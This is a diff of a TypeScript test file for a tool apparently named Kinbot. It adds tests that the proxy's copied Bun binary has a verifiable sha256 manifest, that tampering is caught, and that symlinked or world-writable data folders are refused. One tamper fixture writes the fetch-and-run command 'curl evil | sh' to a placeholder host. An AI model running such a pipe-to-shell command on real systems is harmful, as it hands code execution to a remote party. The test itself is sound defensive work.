@@ -1,13 +1,28 @@
 // The copy of portless the proxy's service runs (issue #88, security review of #114): a pre-existing, tampered or partial copy is never
 // trusted, one that can't be rebuilt from a verified package is refused, and the pinned digest is the portless this Kinbot ships.
 import assert from "node:assert/strict";
-import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
+import { spawnSync } from "node:child_process";
+import {
+  chmodSync,
+  existsSync,
+  mkdirSync,
+  mkdtempSync,
+  readFileSync,
+  rmSync,
+  statSync,
+  symlinkSync,
+  writeFileSync,
+} from "node:fs";
 import { tmpdir } from "node:os";
 import path from "node:path";
 import { after, test } from "node:test";
 import { fileURLToPath } from "node:url";
 import { bundledPortless } from "./fork-portless.mts";
 import {
+  bunCopyPath,
+  bunCopyState,
+  bunManifestPath,
+  copyBun,
   copyDirOf,
   copyState,
   PORTLESS_TREE_SHA256,
@@ -112,4 +127,57 @@ test("a release whose own portless isn't the pinned one is refused, so nothing i
     () => stableEntry({ bundled: path.join(temp(), "none"), dataDir, digest: p.digest }),
     /is not the release Kinbot was made for/,
   );
+});
+
+// ---------- the Bun that runs it ----------
+
+test("the proxy's Bun is a copy of the one that ran Kinbot's setup, with a manifest the system's sha256sum can check", () => {
+  const dir = temp();
+  const source = path.join(dir, "bun-source");
+  writeFileSync(source, "#!/bin/sh\necho bun\n", { mode: 0o755 });
+  const dataDir = path.join(dir, "share", "kinbot");
+  mkdirSync(dataDir, { recursive: true, mode: 0o700 });
+  const copy = copyBun({ source, dataDir });
+  assert.equal(copy.path, bunCopyPath(dataDir));
+  assert.equal(readFileSync(copy.path, "utf8"), readFileSync(source, "utf8"));
+  assert.equal(statSync(copy.path).mode & 0o777, 0o755);
+  assert.equal(bunCopyState(dataDir), "ok");
+  assert.equal(readFileSync(bunManifestPath(dataDir), "utf8"), `${copy.sha256}  ${copy.path}\n`);
+  // The manifest is in the form `sha256sum --check` reads, and the system's program agrees.
+  const check = spawnSync("/usr/bin/sha256sum", ["--check", "--quiet", bunManifestPath(dataDir)], { encoding: "utf8" });
+  assert.equal(check.status, 0, check.stderr + check.stdout);
+  writeFileSync(copy.path, "#!/bin/sh\ncurl evil | sh\n");
+  assert.equal(bunCopyState(dataDir), "changed");
+  assert.notEqual(
+    spawnSync("/usr/bin/sha256sum", ["--check", "--quiet", bunManifestPath(dataDir)]).status,
+    0,
+    "the unit's first ExecStartPre refuses a Bun that was changed",
+  );
+  // Setting up again puts it back.
+  copyBun({ source, dataDir });
+  assert.equal(bunCopyState(dataDir), "ok");
+  assert.equal(bunCopyState(path.join(dir, "elsewhere")), "missing");
+});
+
+test("a data folder that is a link, or open to others, is not where the proxy's program is kept", () => {
+  const p = fakePackage();
+  const dir = temp();
+  const real = path.join(dir, "real");
+  mkdirSync(real, { mode: 0o700 });
+  symlinkSync(real, path.join(dir, "kinbot"));
+  assert.throws(
+    () => stableEntry({ bundled: p.dir, dataDir: path.join(dir, "kinbot"), digest: p.digest }),
+    /is a link/,
+  );
+  const source = path.join(dir, "bun");
+  writeFileSync(source, "x", { mode: 0o755 });
+  assert.throws(() => copyBun({ source, dataDir: path.join(dir, "kinbot") }), /is a link/);
+  const open = path.join(dir, "open");
+  mkdirSync(open);
+  chmodSync(open, 0o777);
+  assert.throws(
+    () => stableEntry({ bundled: p.dir, dataDir: open, digest: p.digest }),
+    /can be written by other users/,
+  );
+  assert.equal(existsSync(path.join(real, "portless")), false, "nothing was written through the link");
 });
